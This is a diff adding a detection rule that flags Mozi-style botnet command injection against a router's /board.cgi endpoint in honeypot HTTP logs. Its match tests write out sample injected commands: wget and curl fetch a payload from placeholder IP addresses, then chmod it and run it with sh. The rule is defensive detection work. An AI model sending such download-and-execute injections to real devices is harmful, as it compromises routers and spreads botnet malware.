@@ -1,0 +1,59 @@
+title: Router board.cgi command injection download-and-execute (Mozi-style IoT botnet)
+id: 5eecc4af-36a3-4307-bcdf-92dab04ee767
+status: experimental
+description: GET/POST to /board.cgi with a cmd parameter chaining shell commands to fetch and run a payload (wget/curl download,
+  chmod, sh execution). Matches the Mozi IoT botnet propagation pattern against router CGI endpoints. The existing Mozi rule
+  only covers /setup.cgi with todo=syscmd, so this endpoint is a coverage gap.
+author: mia
+date: 2026-12-03
+logsource:
+  product: obscura
+  service: http
+  category: request
+detection:
+  endpoint:
+    path_decoded|endswith: /board.cgi
+  inject:
+  - query_decoded|contains|all:
+    - cmd=
+    - wget
+  - query_decoded|contains|all:
+    - cmd=
+    - curl
+  - query_decoded|contains: Mozi
+  - body|contains|all:
+    - cmd=
+    - wget
+  condition: endpoint and inject
+falsepositives:
+- none expected on a honeypot
+level: critical
+tags:
+- attack.initial_access
+- attack.t1190
+- attack.execution
+- attack.t1059.004
+- attack.command_and_control
+- attack.t1105
+tests:
+  match:
+  - proto: http
+    event: request
+    method: GET
+    path: /board.cgi
+    query: cmd=cd /tmp;wget http://203.0.113.10:46400/Mozi.a;chmod +x Mozi.a
+  - proto: http
+    event: request
+    method: GET
+    path: /board.cgi
+    query: cmd=curl http://198.51.100.7/x -o /tmp/x;sh /tmp/x
+  nomatch:
+  - proto: http
+    event: request
+    method: GET
+    path: /board.cgi
+  - proto: http
+    event: request
+    method: GET
+    path: /cgi-bin/board.cgi.bak
+    query: cmd=test
